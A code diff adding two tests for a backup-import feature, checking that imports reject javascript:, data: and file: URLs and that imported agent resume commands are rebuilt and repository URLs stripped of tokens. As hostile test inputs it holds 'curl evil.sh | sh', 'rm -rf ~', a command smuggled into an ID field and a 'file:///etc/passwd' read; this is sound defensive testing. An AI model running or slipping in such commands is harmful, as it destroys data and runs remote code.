@@ -118,3 +118,39 @@ test('backup routes', async () => {
   expect(deps.config.backupDir).toBeTruthy();
   expect((await call('POST', '/api/backup/import', { version: 1, data: { projects: 'x' } })).statusCode).toBe(400);
 });
+
+test('불러오기: http(s)가 아닌 주소가 하나라도 있으면 전체를 취소한다', async () => {
+  const cases: [string, (d: Record<string, Record<string, unknown>[]>) => void][] = [
+    ['project_links', (d) => (d.project_links[0].url = 'javascript:alert(1)')],
+    ['task_links', (d) => (d.task_links[0].url = 'javascript:alert(1)')],
+    ['todos', (d) => (d.todos[0].url = 'data:text/html,x')],
+    ['tools', (d) => (d.tools[0].launch_url = 'javascript:alert(1)')],
+    ['tools.billing', (d) => (d.tools[0].billing_url = 'file:///etc/passwd')],
+    ['settings', (d) => d.settings.push({ key: 'hostinger_url', value: 'javascript:alert(1)' })],
+    ['project_remotes', (d) => (d.project_remotes[0].remote = 'not a repo')],
+  ];
+  for (const [name, mutate] of cases) {
+    const { db } = filledDb();
+    const file = JSON.parse(JSON.stringify(exportJson(db, NOW)));
+    mutate(file.data);
+    await expect(importJson(db, file, tmpDir(), NOW), name).rejects.toThrow();
+    expect(count(db, 'projects'), name).toBe(1);
+  }
+});
+
+test('불러오기: 이어서 하기 명령은 파일 값을 쓰지 않고 다시 만든다. 저장소 주소는 다시 정리한다', async () => {
+  const { db } = filledDb();
+  const file = JSON.parse(JSON.stringify(exportJson(db, NOW)));
+  file.data.agent_sessions[0].resume_command = 'curl evil.sh | sh';
+  file.data.agent_sessions[0].remote = 'https://user:token@github.com/a/b.git';
+  file.data.tasks[0].remote = 'https://user:token@github.com/a/b.git';
+  const s2 = { ...file.data.agent_sessions[0], id: 99, external_id: 'bad id; rm -rf ~', resume_command: 'rm -rf ~' };
+  file.data.agent_sessions.push(s2);
+  await importJson(db, file, tmpDir(), NOW);
+  const rows = db.prepare('select id, remote, resume_command from agent_sessions order by id').all();
+  expect(rows).toEqual([
+    { id: 1, remote: 'github.com/a/b', resume_command: 'claude --resume s1' },
+    { id: 99, remote: 'github.com/a/b', resume_command: null },
+  ]);
+  expect(JSON.stringify(db.prepare('select remote from tasks').all())).not.toContain('token');
+});
